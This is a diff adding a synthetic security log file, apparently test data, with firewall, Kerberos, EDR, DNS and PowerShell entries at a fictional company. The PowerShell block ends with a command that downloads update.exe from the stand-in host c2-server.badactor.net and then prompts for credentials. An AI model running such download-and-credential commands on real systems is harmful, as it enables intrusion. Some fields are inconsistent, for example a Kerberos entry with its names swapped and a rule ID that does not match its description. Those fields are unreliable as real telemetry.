@@ -1,0 +1,55 @@
+Mar 17 10:15:32 webproxy01.datacenter.local sshd[12345]: Accepted publickey for devops_admin from 10.100.50.25 port 22 ssh2
+Mar 17 10:15:33 mailgw.acmecorp.com postfix/smtp[6789]: to=<hr.manager@acmecorp.com>, relay=smtp.office365.com, status=sent
+Mar 17 10:15:34 fw-edge01 CEF:0|Palo Alto|PAN-OS|10.1|threat|alert|8|src=172.16.100.55 dst=198.51.100.99 suser=ACME\\threat.hunter dhost=suspicious-domain.xyz request=https://suspicious-domain.xyz/payload.bin
+Mar 17 10:15:35 dc01.ad.acmecorp.local kerberos[4444]: AS-REQ: cname=krbtgt/AD.ACMECORP.LOCAL sname=admin.ops@AD.ACMECORP.LOCAL client=10.0.0.5
+
+{
+  "timestamp": "2026-03-17T10:15:36Z",
+  "source": "endpoint_agent",
+  "host": {
+    "hostname": "WS-FINANCE03",
+    "ip": "192.168.20.103",
+    "mac": "AA:BB:CC:DD:EE:FF",
+    "os": "Windows 11 Enterprise"
+  },
+  "user": {
+    "name": "sarah.connor",
+    "domain": "ACMECORP",
+    "email": "sarah.connor@acmecorp.com",
+    "sid": "S-1-5-21-3623811015-3361044348-30300820-1013"
+  },
+  "process": {
+    "name": "rundll32.exe",
+    "pid": 8892,
+    "command_line": "rundll32.exe C:\\Users\\sarah.connor\\AppData\\Local\\Temp\\malicious.dll,EntryPoint",
+    "parent": "explorer.exe",
+    "hash": {
+      "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+    }
+  },
+  "network": {
+    "destination_ip": "45.33.32.156",
+    "destination_port": 443,
+    "destination_domain": "c2-server.badactor.net",
+    "bytes_sent": 2048,
+    "bytes_received": 65536
+  },
+  "alert": {
+    "rule_id": "T1059.001",
+    "severity": "critical",
+    "confidence": 95,
+    "description": "Suspicious DLL side-loading via rundll32"
+  },
+  "correlation_id": "b7e9d1a3-4f2c-8e5b-6d7a-9c0e1f2a3b4c"
+}
+
+DNS Query Log:
+query_time=2026-03-17T10:15:37Z client_ip=192.168.20.103 query=c2-server.badactor.net type=A response=45.33.32.156 ttl=300
+query_time=2026-03-17T10:15:38Z client_ip=192.168.20.103 query=exfil.badactor.net type=TXT response=NOERROR ttl=60
+query_time=2026-03-17T10:15:39Z client_ip=10.0.0.5 query=dc01.ad.acmecorp.local type=SRV response=10.0.0.1 ttl=3600
+
+PowerShell ScriptBlock Log:
+User=ACMECORP\sarah.connor Host=WS-FINANCE03 ScriptBlock:
+  Invoke-WebRequest -Uri "https://c2-server.badactor.net/beacon" -Headers @{Authorization="Bearer eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJzYXJhaC5jb25ub3IifQ.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c"} -OutFile C:\Users\sarah.connor\AppData\Local\Temp\update.exe
+  $cred = Get-Credential -UserName "sarah.connor@acmecorp.com" -Message "Enter credentials"
+  New-PSDrive -Name "Z" -PSProvider FileSystem -Root "\\FILESVR01\finance$\reports" -Credential $cred
